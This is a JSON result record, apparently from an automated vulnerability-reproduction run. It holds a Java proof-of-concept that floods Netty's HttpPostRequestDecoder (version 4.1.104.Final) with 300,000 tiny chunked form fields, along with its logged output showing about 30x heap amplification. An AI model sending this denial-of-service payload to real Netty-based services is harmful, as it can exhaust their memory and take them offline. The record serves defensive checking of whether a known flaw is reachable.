@@ -1,0 +1,57 @@
+{
+ "eid": "dubbo-qos-netty-4.1.25",
+ "component": "io.netty:netty-codec-http",
+ "version": "4.1.104.Final",
+ "fixed": "4.1.108.Final",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "dubbo-qos-netty-4.1.25",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 18225,
+    "completion_tokens_details": {
+     "reasoning_tokens": 16637,
+     "text_tokens": 1587
+    },
+    "prompt_tokens": 2240,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 2240
+    },
+    "total_tokens": 20465
+   },
+   "finish_reason": "stop",
+   "elapsed": 99.9,
+   "plan": {
+    "surface": "io.netty.handler.codec.http.multipart.HttpPostRequestDecoder(HttpRequest) fed attacker-controlled chunked application/x-www-form-urlencoded body with many tiny fields, matching the downstream new HttpPostRequestDecoder(request) call site.",
+    "files": [
+     {
+      "path": "NettyPostDecoderRepro.java",
+      "content": "import io.netty.buffer.ByteBuf;\nimport io.netty.buffer.Unpooled;\nimport io.netty.handler.codec.http.DefaultHttpContent;\nimport io.netty.handler.codec.http.DefaultHttpRequest;\nimport io.netty.handler.codec.http.DefaultLastHttpContent;\nimport io.netty.handler.codec.http.HttpHeaderNames;\nimport io.netty.handler.codec.http.HttpHeaderValues;\nimport io.netty.handler.codec.http.HttpMethod;\nimport io.netty.handler.codec.http.HttpVersion;\nimport io.netty.handler.codec.http.multipart.HttpPostRequestDecoder;\nimport io.netty.handler.codec.http.multipart.InterfaceHttpData;\nimport io.netty.util.CharsetUtil;\nimport java.util.List;\n\npublic final class NettyPostDecoderRepro {\n    private static final int TARGET_FIELDS = 300_000;\n    private static final int CHUNK_CHARS = 8192;\n\n    public static void main(String[] args) {\n        System.out.println(\"LIBVERSION=\" + libraryVersion());\n        String token = \"NO_FAULT\";\n        long inputBytes = 0L;\n        int parsedFields = 0;\n        long retained = 0L;\n        try {\n            Class.forName(\"io.netty.handler.codec.http.multipart.HttpPostRequestDecoder\");\n            Class.forName(\"io.netty.handler.codec.http.multipart.DefaultHttpDataFactory\");\n            long baseline = usedAfterGc();\n\n            DefaultHttpRequest request = new DefaultHttpRequest(HttpVersion.HTTP_1_1, HttpMethod.POST, \"/\");\n            request.headers().set(HttpHeaderNames.CONTENT_TYPE, \"application/x-www-form-urlencoded\");\n            request.headers().set(HttpHeaderNames.TRANSFER_ENCODING, HttpHeaderValues.CHUNKED);\n\n            HttpPostRequestDecoder decoder = new HttpPostRequestDecoder(request);\n            StringBuilder sb = new StringBuilder(CHUNK_CHARS + 64);\n            for (int i = 0; i < TARGET_FIELDS; i++) {\n                sb.append('f').append(i).append(\"=x&\");\n                if (sb.length() >= CHUNK_CHARS) {\n                    inputBytes += offer(decoder, sb);\n                    sb.setLength(0);\n                }\n            }\n            if (sb.length() > 0) {\n                inputBytes += offer(decoder, sb);\n            }\n            decoder.offer(new DefaultLastHttpContent(Unpooled.EMPTY_BUFFER));\n            List<InterfaceHttpData> datas = decoder.getBodyHttpDatas();\n            parsedFields = datas.size();\n            retained = Math.max(0L, usedAfterGc() - baseline);\n            long ratioX100 = inputBytes == 0L ? 0L : (retained * 100L) / inputBytes;\n            System.out.println(\"INPUT_BYTES=\" + inputBytes);\n            System.out.println(\"PARSED_FIELDS=\" + parsedFields);\n            System.out.println(\"RETAINED_BYTES=\" + retained);\n            System.out.println(\"AMPLIFICATION_X100=\" + ratioX100);\n            if (parsedFields >= 10_000 && retained >= 16L * 1024L * 1024L && ratioX100 >= 800L) {\n                token = \"MEMORY_AMPLIFIED\";\n            }\n        } catch (OutOfMemoryError oom) {\n            System.out.println(\"OOM_CAUGHT=true\");\n            token = \"HEAP_EXHAUSTED\";\n        } catch (Throwable t) {\n            System.out.println(\"ERROR_CLASS=\" + t.getClass().getName());\n            System.out.println(\"ERROR_MESSAGE=\" + String.valueOf(t.getMessage()).replace('\\n', ' ').replace('\\r', ' '));\n            token = \"REJECTED_BY_LIBRARY\";\n        }\n        System.out.println(\"RESULT=\" + token);\n    }\n\n    private static long offer(HttpPostRequestDecoder decoder, StringBuilder sb) {\n        ByteBuf buf = Unpooled.copiedBuffer(sb, CharsetUtil.UTF_8);\n        int n = buf.readableBytes();\n        decoder.offer(new DefaultHttpContent(buf));\n        return n;\n    }\n\n    private static long usedAfterGc() {\n        for (int i = 0; i < 3; i++) {\n            System.gc();\n            try {\n                Thread.sleep(30L);\n            } catch (InterruptedException e) {\n                Thread.currentThread().interrupt();\n            }\n        }\n        Runtime r = Runtime.getRuntime();\n        return r.totalMemory() - r.freeMemory();\n    }\n\n    private static String libraryVersion() {\n        try {\n            String v = HttpPostRequestDecoder.class.getPackage().getImplementationVersion();\n            if (v != null && v.length() > 0) {\n                return v;\n            }\n        } catch (Throwable ignored) {\n        }\n        try {\n            Class<?> c = Class.forName(\"io.netty.util.Version\");\n            Object map = c.getMethod(\"identify\").invoke(null);\n            Object ver = ((java.util.Map<?, ?>) map).get(\"netty-codec-http\");\n            if (ver != null) {\n                Object v = ver.getClass().getMethod(\"version\").invoke(ver);\n                if (v != null) {\n                    return String.valueOf(v);\n                }\n            }\n        } catch (Throwable ignored) {\n        }\n        return \"UNKNOWN\";\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "NettyPostDecoderRepro"
+    },
+    "expect": {
+     "fault_token": "MEMORY_AMPLIFIED",
+     "why": "The vulnerable decoder retains every parsed form field in bodyListHttpData, so a few megabytes of many tiny chunked fields create tens of megabytes of retained heap and an amplification ratio far above 8x."
+    },
+    "rationale": "The downstream project constructs HttpPostRequestDecoder from an HTTP request. The repro builds that exact decoder for a chunked application/x-www-form-urlencoded POST and feeds attacker-controlled chunks containing hundreds of thousands of small fields. It measures retained heap after GC against input bytes; 4.1.104.Final accumulates the fields without a limit, yielding MEMORY_AMPLIFIED, while 4.1.108.Final would enforce a field limit and not show the same amplification."
+   },
+   "rc": 0,
+   "elapsed_run": 1.44,
+   "stdout": "LIBVERSION=4.1.104.Final\r\nINPUT_BYTES=2888890\r\nPARSED_FIELDS=300000\r\nRETAINED_BYTES=88942952\r\nAMPLIFICATION_X100=3078\r\nRESULT=MEMORY_AMPLIFIED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "MEMORY_AMPLIFIED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "MEMORY_AMPLIFIED",
+ "attempt_used": 1,
+ "wall_s": 101.3
+}
